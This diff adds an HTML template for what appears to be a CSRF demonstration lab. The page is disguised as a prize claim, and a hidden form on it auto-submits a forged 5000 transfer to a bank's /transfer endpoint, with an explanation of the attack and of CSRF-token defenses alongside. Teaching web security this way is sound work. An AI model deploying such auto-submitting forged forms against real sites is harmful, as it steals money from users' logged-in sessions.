@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Claiming your prize...</title>
+    <link rel="stylesheet" href="/attacker-style.css">
+</head>
+
+<body class="attacker-page">
+    <div class="attack-container">
+        <h1>🎁 Claiming your prize...</h1>
+        <p class="subtitle">Verifying your eligibility...</p>
+
+        <!-- POST-based CSRF Attack -->
+        <!-- This hidden form auto-submits a POST request to the bank's transfer endpoint -->
+        <form id="csrf-form" action="<%= bankUrl %>/transfer" method="POST" style="display:none">
+            <input type="hidden" name="to" value="attacker" />
+            <input type="hidden" name="amount" value="5000" />
+        </form>
+
+        <div class="loader"></div>
+        <p id="status" class="status-text">Processing...</p>
+
+        <!-- Explanation (shown before auto-submit, with delay) -->
+        <div class="explain-box">
+            <h3>🔍 POST-based CSRF Attack</h3>
+            <div class="code-block">
+                <pre><code>&lt;form id="csrf-form" action="<%= bankUrl %>/transfer" method="POST" style="display:none"&gt;
+  &lt;input type="hidden" name="to" value="attacker" /&gt;
+  &lt;input type="hidden" name="amount" value="5000" /&gt;
+&lt;/form&gt;
+
+&lt;script&gt;
+  // Auto-submit after 2 seconds
+  setTimeout(() =&gt; document.getElementById('csrf-form').submit(), 2000);
+&lt;/script&gt;</code></pre>
+            </div>
+            <p><strong>What will happen:</strong></p>
+            <ul>
+                <li>A hidden form on this page will auto-submit in <strong id="countdown">3</strong> seconds</li>
+                <li>It sends a POST request to the bank's <code>/transfer</code> endpoint</li>
+                <li>Your session cookies are attached automatically by the browser</li>
+                <li>No CSRF token is included (the attacker doesn't know it!)</li>
+                <li>If CSRF protection is OFF, ₹5,000 will be transferred to the attacker</li>
+                <li>If CSRF protection is ON, the transfer will be <strong>BLOCKED</strong>! 🛡️</li>
+            </ul>
+            <p class="defense-note">🛡️ <strong>Defense:</strong> CSRF Tokens prevent this attack. The form needs a
+                valid token that only the legitimate site knows.</p>
+        </div>
+
+        <a href="/" class="btn-back" id="cancel-btn">❌ Cancel Attack</a>
+    </div>
+
+    <script>
+        // Countdown and auto-submit
+        let count = 3;
+        const countdownEl = document.getElementById('countdown');
+        const statusEl = document.getElementById('status');
+
+        const interval = setInterval(() => {
+            count--;
+            countdownEl.textContent = count;
+            if (count <= 0) {
+                clearInterval(interval);
+                statusEl.textContent = '🚀 Submitting forged transfer request...';
+                // Auto-submit the hidden form
+                document.getElementById('csrf-form').submit();
+            }
+        }, 1000);
+
+        // Cancel button
+        document.getElementById('cancel-btn').addEventListener('click', (e) => {
+            clearInterval(interval);
+            statusEl.textContent = '❌ Attack cancelled.';
+            e.preventDefault();
+            window.location.href = '/';
+        });
+    </script>
+</body>
+
+</html>
